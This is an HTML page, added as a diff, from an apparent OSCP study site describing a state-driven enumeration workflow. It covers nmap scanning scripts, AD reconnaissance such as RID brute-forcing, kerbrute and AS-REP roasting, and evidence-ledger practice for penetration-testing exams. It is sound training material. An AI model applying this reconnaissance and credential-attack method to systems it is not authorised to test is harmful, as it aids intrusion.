@@ -1,0 +1,440 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta content="width=device-width,initial-scale=1" name="viewport">
+<title>OSCP Enumeration Flow</title>
+<meta content="State-driven OSCP enumeration workflow with native fallbacks, dependency tracing, internal discovery, and a progressive niche sweep" name="description">
+<link href="style.css" rel="stylesheet">
+<link href="layout.css" rel="stylesheet">
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon">
+<link rel="stylesheet" href="study.css">
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a aria-current="true" href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html" aria-current="page">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="Enumerate pages"><a href="enumeration.html" aria-current="page">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a></nav></header><div class="reference-utilities" data-layout-ui=""><details class="oscp-safety-banner" id="oscp-tool-policy-warning"><summary>OSCP tool rules</summary><div class="utility-body"><strong>Check the function and prerequisites.</strong> Tool names do not grant permission. Verify exact flags, modules, spoofing/automation restrictions, and Metasploit one-target limits. <a href="oscp-tool-safety.html?study=pen200">Review tool eligibility and command prerequisites</a>.</div></details><details class="study-settings"><summary>Study settings</summary><div class="study-bar" data-layout-ui=""><label for="study-mode-select">Study mode</label><select id="study-mode-select" disabled><option value="all">All content</option><option value="pen200">OSCP / PEN-200</option><option value="gxpn">GXPN</option><option value="gxcs">GXCS</option><option value="gxpt">GXPT</option><option value="osep">OSEP</option><option value="cissp">CISSP</option><option value="cpts">CPTS</option></select><button type="button" class="btn" id="study-mode-apply" disabled>Apply</button><a href="study-hub.html">Study routes</a><a href="index.html?study=all#encyclopedia-map">All content</a><p class="study-mode-status" id="study-mode-status" role="status" aria-live="polite">Study controls need JavaScript. The static Study routes and All content links work without it.</p><div class="study-save-actions" id="study-save-actions" hidden><button class="btn" type="button" id="study-switch-export">Export study recovery</button><button class="btn" type="button" id="study-switch-continue">Continue after export</button><button class="btn" type="button" id="study-switch-cancel">Stay on this page</button></div></div>
+</details></div><noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+<main class="wrap" data-collapse="h2" id="main-content" tabindex="-1"><h1>Enumeration by current state</h1>
+<aside class="callout good novice-primer">New to this? <strong>Enumeration = find out everything about a target before attacking it.</strong> Work top to bottom: scan all ports, then for each open port open <a href="services.html">Services</a> to see what to run. Every time you get a new credential, hostname, or shell, come back and re-do the relevant checks — that is what "by current state" means. In a hurry use the <a href="exam.html">Exam fast card</a>.</aside><p class="note">After the first pass: <a href="credential-workflows.html">Credential tasks</a> · <a href="script-workflows.html">Script tasks</a> · <a href="access-card.html">Access comparison card</a> · <a href="stuck-notes.html#any-phase">Stuck? General checklist</a>.</p><p class="lede task-purpose">Build a service map, an access map and one next test. Use the shared steps, then choose the standalone or AD branch.</p><div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="first-pass">General first pass — standalone hosts and AD CORE</option><option value="first-pass-standalone">Standalone branch: turn services into one foothold lead</option><option value="first-pass-ad">AD branch: map identity and reachability before choosing an edge</option><option value="first-pass-ledger">Completion test and evidence ledger</option><option value="reset">The context reset CORE</option><option value="external">External baseline CORE</option><option value="nav-fast-sweep-wrappers">Optional one-shot sweep wrappers</option><option value="hostname">A hostname changes the surface CORE</option><option value="credential">Credential differential CORE</option><option value="shell">Local shell: map the new vantage point CORE</option><option value="manual-privesc">Manual privilege-escalation fallback CORE</option><option value="dependencies">Follow the privileged consumer CORE</option><option value="ad-fallback">Windows and AD native fallbacks SECOND PASS</option><option value="relay">Relay precondition gate CHECK POLICY</option><option value="niche">Niche sweep OPEN AFTER CORE</option><option value="stuck">Ten-minute second pass</option><option value="nav-verification-sources">Verification sources</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>49</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-minor"><a href="#local-control-context">Local debug and management consumers</a></li><li class="topic-major"><a href="#first-pass">General first pass — standalone hosts and AD CORE</a></li><li class="topic-minor"><a href="#first-pass-standalone">Standalone branch: turn services into one foothold lead</a></li><li class="topic-minor"><a href="#first-pass-ad">AD branch: map identity and reachability before choosing an edge</a></li><li class="topic-minor"><a href="#first-pass-ledger">Completion test and evidence ledger</a></li><li class="topic-major"><a href="#reset">The context reset CORE</a></li><li class="topic-major"><a href="#external">External baseline CORE</a></li><li class="topic-minor"><a href="#nav-fast-sweep-wrappers">Optional one-shot sweep wrappers</a></li><li class="topic-major"><a href="#hostname">A hostname changes the surface CORE</a></li><li class="topic-major"><a href="#credential">Credential differential CORE</a></li><li class="topic-major"><a href="#shell">Local shell: map the new vantage point CORE</a></li><li class="topic-minor"><a href="#nav-linux-identity-network">Linux: identity + network</a></li><li class="topic-minor"><a href="#nav-windows-identity-network">Windows: identity + network</a></li><li class="topic-major"><a href="#manual-privesc">Manual privilege-escalation fallback CORE</a></li><li class="topic-minor"><a href="#nav-second-pass-local-secrets-and-operational-residue">Second pass: local secrets and operational residue SECOND PASS</a></li><li class="topic-minor"><a href="#nav-linux">Linux</a></li><li class="topic-minor"><a href="#nav-windows">Windows</a></li><li class="topic-major"><a href="#dependencies">Follow the privileged consumer CORE</a></li><li class="topic-minor"><a href="#nav-linux-dependency-tracing">Linux dependency tracing</a></li><li class="topic-minor"><a href="#nav-windows-dependency-tracing">Windows dependency tracing</a></li><li class="topic-minor"><a href="#nav-second-pass-unusual-local-privilege-dependencies">Second pass: unusual local privilege dependencies SECOND PASS</a></li><li class="topic-major"><a href="#ad-fallback">Windows and AD native fallbacks SECOND PASS</a></li><li class="topic-minor"><a href="#nav-built-in-windows-discovery">Built-in Windows discovery</a></li><li class="topic-minor"><a href="#nav-smb-rpc-manual-fallback">SMB / RPC manual fallback</a></li><li class="topic-minor"><a href="#nav-read-only-powerview-query-set">Read-only PowerView query set</a></li><li class="topic-minor"><a href="#nav-direct-sharphound-fallback">Direct SharpHound fallback</a></li><li class="topic-major"><a href="#relay">Relay precondition gate CHECK POLICY</a></li><li class="topic-major"><a href="#niche">Niche sweep OPEN AFTER CORE</a></li><li class="topic-minor"><a href="#nav-uncommon-remote-services-and-first-questions">Uncommon remote services and first questions NICHE</a></li><li class="topic-minor"><a href="#niche-rmi-jmx">1099 · Java RMI / JMX registry</a></li><li class="topic-minor"><a href="#niche-mqtt">1883 / 8883 · MQTT broker</a></li><li class="topic-minor"><a href="#niche-zookeeper">2181 · ZooKeeper</a></li><li class="topic-minor"><a href="#niche-etcd">2379 · etcd client API</a></li><li class="topic-minor"><a href="#niche-consul">8500 · Consul catalog</a></li><li class="topic-minor"><a href="#niche-oracle">1521 · Oracle TNS</a></li><li class="topic-minor"><a href="#niche-ipmi">623/udp · IPMI (BMC)</a></li><li class="topic-minor"><a href="#niche-x11">6000-6005 · X11</a></li><li class="topic-minor"><a href="#niche-finger">79 · Finger</a></li><li class="topic-minor"><a href="#niche-aerospike">3000 · Aerospike database</a></li><li class="topic-minor"><a href="#nav-web-edge-case-sweep">Web edge-case sweep NICHE</a></li><li class="topic-minor"><a href="#nav-local-oddities-sweep">Local oddities sweep NICHE</a></li><li class="topic-major"><a href="#stuck">Ten-minute second pass</a></li><li class="topic-minor"><a href="#nav-re-read-the-evidence">Re-read the evidence</a></li><li class="topic-minor"><a href="#nav-choose-one-changed-state">Choose one changed state</a></li><li class="topic-minor"><a href="#nav-use-one-independent-interface">Use one independent interface</a></li><li class="topic-minor"><a href="#nav-trace-one-privileged-consumer">Trace one privileged consumer</a></li><li class="topic-minor"><a href="#nav-open-one-niche-drawer">Open one niche drawer</a></li><li class="topic-minor"><a href="#nav-rotate-with-a-handoff-note">Rotate with a handoff note</a></li><li class="topic-major"><a href="#nav-verification-sources">Verification sources</a></li></ul></nav><p class="topic-empty" hidden>No matching titles. Use Search site to search inside the notes.</p></details><h2 id="first-pass">General first pass — standalone hosts and AD <span class="tag core">CORE</span></h2>
+<nav class="branch-links" aria-label="First-pass branches"><a href="#first-pass-standalone">Standalone branch</a><a href="#first-pass-ad">AD branch</a><a href="#first-pass-ledger">Completion test</a></nav><p>Finish the first pass with three things: a service map, an identity/access map, and one next test supported by evidence. Start with the same host census for Linux, Windows and domain members; add the AD branch when supplied credentials or protocol evidence identify a domain. A port number or a tool label is a lead, not proof of a role or privilege.</p>
+<div class="table-wrap"><table class="matrix responsive-matrix" data-mobile-layout="labeled-rows"><caption>First-pass order and the result that moves you forward</caption><thead><tr><th>Order</th><th>Do</th><th>Required result</th><th>If it fails</th></tr></thead><tbody>
+<tr><td data-label="Order">1 · Scope and route</td><td data-label="Do">List assigned hosts, source interface/route and current identity. Check VPN/tunnel and one known service.</td><td data-label="Required result">Exact targets and a working vantage point.</td><td data-label="If it fails">Fix routing/transport before changing credentials or choosing exploits.</td></tr>
+<tr><td data-label="Order">2 · Host census</td><td data-label="Do">Use a priority TCP view to start reading services; complete all TCP and a recorded UDP sample.</td><td data-label="Required result">Open ports, names/roles and scan completion/error status.</td><td data-label="If it fails">No ping reply is not “down”; empty/partial scans need a focused recheck.</td></tr>
+<tr><td data-label="Order">3 · Service question</td><td data-label="Do">Use a native client/browser on each discovered service, preserving scheme, port, hostname and realm.</td><td data-label="Required result">Protocol/app, anonymous capability and one useful file/config/name.</td><td data-label="If it fails">Separate timeout, TLS, protocol mismatch, refusal and denied access.</td></tr>
+<tr><td data-label="Order">4 · Identity comparison</td><td data-label="Do">Validate one supplied/recovered pair at a known endpoint in the correct realm; compare only discovered services.</td><td data-label="Required result">Authentication, readable resources, logon rights and admin checks recorded separately.</td><td data-label="If it fails">Stop on invalid credentials or lockout warnings; diagnose realm/name/time/security requirements.</td></tr>
+<tr><td data-label="Order">5 · Choose a branch</td><td data-label="Do">Standalone: rank the strongest service/configuration lead. AD: map readable directory/share data, rights and host access.</td><td data-label="Required result">A bounded target + identity + prerequisite + expected result.</td><td data-label="If it fails">Use one independent/manual interface before declaring the question exhausted.</td></tr>
+<tr><td data-label="Order">6 · Prove one step</td><td data-label="Do">Validate the prerequisite and use the smallest required action. Save evidence and a rollback baseline before a change.</td><td data-label="Required result">Actual shell, read/write primitive or new identity, not only a scanner label.</td><td data-label="If it fails">Record the failed discriminator; choose the next justified lead.</td></tr>
+<tr><td data-label="Order">7 · Reset or hand off</td><td data-label="Do">Re-map after a hostname, credential, shell, privilege or route changes. Otherwise stop the broad reruns.</td><td data-label="Required result">A delta from the previous state and a precise next question.</td><td data-label="If it fails">After a time-boxed attempt without new evidence, rotate with a handoff note.</td></tr>
+</tbody></table></div>
+<h3 id="first-pass-standalone">Standalone branch: turn services into one foothold lead</h3><p class="note"><strong>One ledger per independent box:</strong> panel IP/objective, full TCP and initial UDP coverage, every observed service and web listener, raw error status, one foothold lead and its success signal. Mark confirmed, bounded negative, failed/partial or not run. A foothold on box A does not complete enumeration on B or C. <a href="web-card.html#first">Web first pass</a> · <a href="lpe-card.html">Local first pass after shell</a>.</p><p class="note">Prioritize <a href="credential-workflows.html#artifact-inspection">known artifacts and their readers</a>, full process arguments and privileged consumers. New credentials refresh affected capabilities; they do not automatically require another dump or every-service retry.</p>
+<ol><li>Read every discovered protocol, including nonstandard ports. HTTP: browser/GET, redirects, source/JS, roles and a wildcard-response baseline before fuzzing. SMB/FTP/NFS: list allowed resources and inspect only needed files. SSH/RDP/WinRM/database: identify the realm and required logon/capability, then test a known pair when available.</li>
+<li>Compare product/build clues with the actual configuration and exploit prerequisites. Rank reproducible exposed files, credentials, writable consumers and evidenced application bugs above a banner-only CVE guess.</li>
+<li>Before choosing a shell path, confirm command execution with a harmless proof, the correct interpreter/architecture, a writable path and a working callback route. Use the <a href="web-card.html">web card</a> and <a href="shell-card.html">shell/transfer card</a> for the observed service.</li>
+<li>After a shell, record the effective identity, token/groups, listeners, routes, applications and scheduled consumers. Follow the <a href="lpe-card.html">local privilege card</a>; a discovered domain membership or internal route adds the AD branch without erasing the host’s standalone leads.</li></ol>
+<h3 id="first-pass-ad">AD branch: map identity and reachability before choosing an edge</h3><p class="note"><a href="credential-workflows.html#source-choice">Choose collection by source and goal</a>. With established management access, start local context now; with a named readable artifact, inspect that artifact now. Separate current process rights from the remote caller, and recheck the remaining assigned host/realm objectives after each transition.</p>
+<ol><li>Identify the domain DNS name, DC FQDN/IP, assigned member hosts, and your current local/domain identity. Verify resolution and measured clock skew before Kerberos. SMB, LDAP, Kerberos or AD CS failure can reflect policy/transport rather than a wrong password.</li>
+<li><strong>No domain credential yet?</strong> AutoRecon will not build this for you — do it by hand. Try <a href="services.html#nav-135-139-445-smb-rpc">guest/anonymous SMB and, if it answers, a RID brute</a> for a user list; add names from the web/OSINT surface and validate them with <a href="services.html#nav-88-kerberos">Kerberos user enumeration (kerbrute)</a>. Then <a href="ad.html#nav-roasting-and-credential-material">AS-REP roast</a> any pre-authentication-disabled account with no password, crack it offline, and that first credential re-enters the validated-pair step below. A disabled guest, required SMB signing or an empty roast is a dead end to record, not a step to retry blindly.</li>
+<li>Validate the supplied pair once against a known domain endpoint with explicit domain context; obtain lockout policy when readable. Then test that pair against observed services on assigned hosts. Domain credentials and recovered local credentials need different realms; use <code>--local-auth</code> only for the local-account branch.</li>
+<li>Read users/groups/descriptions and selected shares. Start graph collection with <code>DCOnly</code> for directory relationships; host/session collection needs separately scoped computer targets. Treat missing sessions and local-admin edges as unmeasured in this first collection.</li>
+<li>For each plausible edge, record source identity, target object/host, effective right, reachable service, required credential form, expected result and rollback. Verify the edge on the target. Choose one host/identity transition; separate roasting, sensitive-secret extraction and state changes from the inventory pass.</li>
+<li>Mark the new identity/host owned only after proving its capability, then repeat the relevant access/share/graph checks. Keep a dependency chain across assigned hosts. <a href="ad.html#ad-assumed-breach">Bounded AD start</a> · <a href="ad.html#ad-collection">collection sequence</a> · <a href="nxc-modules.html">NetExec catalogue</a>.</li></ol>
+<h3 id="first-pass-ledger">Completion test and evidence ledger</h3>
+<p>For each host/service, retain: source route and identity; IP/FQDN/port/transport; exact tool/build and command; raw result/time; anonymous versus authenticated capability; tested coverage; failure cause or next test. Label observations <strong>confirmed</strong>, <strong>tested absent within stated coverage</strong>, or <strong>unresolved/unmeasured</strong>. Access denied, missing helpers, a scan error, an empty parser result and UDP <code>open|filtered</code> do not establish absence.</p>
+<p>The first pass is complete when required scans have finished, every discovered service has a recorded disposition, supplied credentials have an access map, and your next action has an observable success/failure test. It does not require cracking everything, finding every CVE or exhausting the directory. Use a 15–20 minute review point as a planning heuristic; slow scans can continue while you read completed output. Choose one supported hypothesis, record what would disprove it, and rotate when a bounded attempt adds no evidence.</p>
+<p class="note"><strong>Standalone handoff — state it in one line before you move:</strong> what you hold → what it implies → where it hands off. A readable config or credential → an identity you can test → the <a href="credential-workflows.html#standalone-credential-flow">standalone credential route</a>. A foothold shell → a user context and its privileged consumers → <a href="privesc.html#linux-privilege-escalation-first-pass">Linux</a> or <a href="privesc.html#windows-privilege-escalation-first-pass">Windows</a> privilege escalation. Local admin / SYSTEM → full host secrets → <a href="creds-card.html#cc-sam">host credential collection</a>. If the "implies" step is a guess rather than a tested fact, that guess is your next test, not the handoff.</p>
+<p class="note">Primary references checked 2026-10-10: <a href="https://nmap.org/book/man-host-discovery.html">Nmap discovery</a>, <a href="https://nmap.org/book/man-port-scanning-techniques.html">port states</a>, <a href="https://nmap.org/book/man-version-detection.html">version probes</a>, <a href="https://www.netexec.wiki/smb-protocol/authentication/checking-credentials-domain">domain auth</a>, <a href="https://www.netexec.wiki/smb-protocol/authentication/checking-credentials-local">local auth</a>, <a href="https://www.netexec.wiki/ldap-protocol/bloodhound-ingestor">BloodHound ingestion</a>, <a href="https://learn.microsoft.com/en-us/troubleshoot/windows-server/windows-security/kerberos-authentication-troubleshooting-guidance">Kerberos failures</a>, <a href="https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-signing">LDAP security</a> and <a href="oscp-tool-safety.html#matrix">current exam-function review</a>. Workflow order/time boxes are practical design choices; tool behavior is version dependent.</p>
+<details class="page-help state-routing" data-layout-ui=""><summary>Changed state? Open routes and reset guidance</summary><div class="page-help-body"><p class="study-safety-link"><a href="oscp-tool-safety.html#enum-accelerators">OSCP enumeration: PrivescCheck, pspy, PowerView, Seatbelt + AutoRecon overlap</a></p><p class="lede">Start with what you have now. Run the relevant check and record what changed. Repeat the relevant service and privilege checks after a new hostname, credential, shell, identity, privilege or route. Open less common checks after the core path.</p><p class="chain-link"><strong>Have a finding but no next step?</strong> <a href="chains.html">Follow the matching chain</a>.</p>
+<p class="note"><strong>This page answers “what do I do from my current state?”</strong> For “have I done everything?” use the <a href="cheatsheet.html">Checklist</a>; for fast command forms and the exam red-lines, use the <a href="exam.html">Exam card</a>.</p>
+
+
+<div class="hero-meta"><span class="tag core">CORE</span><span class="tag second">SECOND PASS</span><span class="tag advanced">NICHE</span><span class="tag manual">READ-ONLY FIRST</span></div>
+<div aria-label="Choose your current state" class="state-grid">
+<a class="state-card urgent" href="#external"><b>I only have an IP</b><span>Complete ports, names, versions, and service-native first passes.</span></a>
+<a class="state-card" href="#hostname"><b>I found a hostname</b><span>Resolve it everywhere; repeat HTTP, TLS, Kerberos, LDAP, and share checks by name.</span></a>
+<a class="state-card" href="#credential"><b>I have a credential</b><span>Check where it works and what access it gives.</span></a>
+<a class="state-card" href="#shell"><b>I have a shell</b><span>Check identity, internal access, secrets, scheduled jobs and privileged processes.</span></a>
+<a class="state-card" href="#reset"><b>I am root/admin or pivoted</b><span>Re-enumerate from the new identity and route before escalating complexity.</span></a>
+<a class="state-card" href="#stuck"><b>I am stuck</b><span>Run the bounded second pass, then open the niche sweep.</span></a>
+</div>
+<div class="action-line"><strong>DO THIS NOW</strong><span>Write one line with <code>state → observation → smallest next test</code>. If the next command does not test that line, return to the last state change.</span></div>
+<nav aria-label="Enumeration sections" class="mini-nav">
+<a href="#first-pass">General first pass</a>
+<a href="#reset">Reset triggers</a><a href="#external">External</a><a href="#credential">Credentials</a>
+<a href="#shell">Local shell</a><a href="#manual-privesc">Manual privesc</a><a href="#dependencies">Dependencies</a><a href="#ad-fallback">AD fallbacks</a>
+<a href="#relay">Relay decision</a><a href="#niche">Niche sweep</a><a href="#stuck">Stuck loop</a>
+</nav>
+</div></details><h2 id="reset">The context reset <span class="tag core">CORE</span></h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">The context reset CORE reference table</caption><thead><tr><th>What changed?</th><th>Re-run immediately</th><th>Question to answer</th></tr></thead><tbody>
+<tr><td>Raw IP → hostname/domain</td><td>HTTP Host/SNI, DNS, SMB, LDAP and Kerberos by name</td><td>Was an application or identity boundary hidden by the IP?</td></tr>
+<tr><td>Anonymous → valid credential</td><td>Every discovered service, shares, directory, databases and remote-management paths</td><td>Where does authentication work, and where does it grant capability?</td></tr>
+<tr><td>Remote → local shell</td><td>Identity, token/groups, listeners, routes, DNS, configs, scheduled consumers</td><td>What can this host see or execute that the attack host cannot?</td></tr>
+<tr><td>User → root/admin</td><td>Secrets, sessions, tickets, protected configs, internal services and neighboring hosts</td><td>Which new identity or route is now available?</td></tr>
+<tr><td>New route/subnet</td><td>Interfaces, routes, neighbors, scoped host discovery, ports and names</td><td>What is reachable only from this vantage point?</td></tr>
+<tr><td>New domain identity/group</td><td>LDAP/SMB access, BloodHound ownership, local-admin map and logon rights</td><td>Which directory and host edges changed?</td></tr>
+</tbody></table></div>
+<div class="recheck-strip"><strong>Stop condition:</strong> do not run the same broad scan again without a changed vantage point, identity, hostname, port set, or hypothesis. A reset is deliberate comparison—not repetition for comfort.</div>
+<h2 id="external">External baseline <span class="tag core">CORE</span></h2><details class="study-compatibility" data-layout-ui="" data-study-modes="gxpt"><summary>Study relevance: GXPT</summary><div><ul><li data-study-tag="gxpt"><strong>GXPT P06 · Direct</strong><br>Related baseline material for host, service and vulnerability scanning; the remaining required depth is: Time-bounded selection and credential-coverage interpretation on changed topology. <a href="study-gxpt.html#objective-map">Route status</a> · <a href="https://www.giac.org/certifications/experienced-penetration-tester-gxpt">Public scope source</a>. Crosswalk reviewed 2026-10-05; partial coverage. Exam permission and learner completion are not implied.</li></ul></div></details>
+<p>Use one assigned host per scan directory. Read a quick view while the all-port scan runs; do not call the quick view complete coverage. Copy each step into the same Kali Bash session so <code>SCAN_DIR</code> is retained. Through TCP SOCKS use <code>proxychains -q</code> with TCP connect scans; UDP needs a route/transport that carries it.</p>
+<p class="command-context">Kali · Bash · one host; unique output directory and priority view</p>
+<pre data-copy-shell="bash" id="first-pass-priority"><button class="copy" type="button">copy</button><code>: "${IP:?Set IP to one assigned host}"
+mkdir -p "scans/$IP"
+SCAN_DIR=$(mktemp -d "scans/$IP/pass-XXXXXX")
+export SCAN_DIR
+nmap -n -Pn -sT --top-ports 1000 -oA "$SCAN_DIR/tcp-priority" "$IP"</code></pre>
+<p class="command-context">Kali · Bash · complete TCP; preserve completion status and errors</p>
+<pre data-copy-shell="bash" id="first-pass-full-tcp"><button class="copy" type="button">copy</button><code>: "${SCAN_DIR:?Run the priority/setup block first}"
+if nmap -n -Pn -sT -p- -oA "$SCAN_DIR/full-tcp" "$IP" 2&gt;"$SCAN_DIR/full-tcp.errors"; then
+  printf 'success\n' &gt; "$SCAN_DIR/full-tcp.status"
+else
+  printf 'failed\n' &gt; "$SCAN_DIR/full-tcp.status"
+  printf 'Read the raw output and full-tcp.errors; coverage is incomplete.\n'
+fi</code></pre>
+<p class="command-context">Kali · Bash · completed full TCP only; empty/failed results never trigger a default-port scan</p>
+<pre data-copy-shell="bash" id="first-pass-services"><button class="copy" type="button">copy</button><code>if grep -qx success "$SCAN_DIR/full-tcp.status" 2&gt;/dev/null; then
+  PORTS=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open[[:space:]]/ {print $1}' "$SCAN_DIR/full-tcp.nmap" | sort -nu | paste -sd,)
+  if [ -n "$PORTS" ]; then
+    nmap -n -Pn -sT -sV -p "$PORTS" -oA "$SCAN_DIR/services" "$IP"
+  else
+    printf 'No open TCP ports parsed; inspect raw coverage and recheck one expected service.\n'
+  fi
+else
+  printf 'Full TCP scan unfinished or failed; inspect raw output before service probing.\n'
+fi</code></pre>
+<p class="command-context">Kali · Bash · recorded UDP sample; raw-packet/root access required</p>
+<pre data-copy-shell="bash" id="first-pass-udp"><button class="copy" type="button">copy</button><code>sudo nmap -n -Pn -sU --top-ports 50 -oA "$SCAN_DIR/top-udp" "$IP"</code></pre>
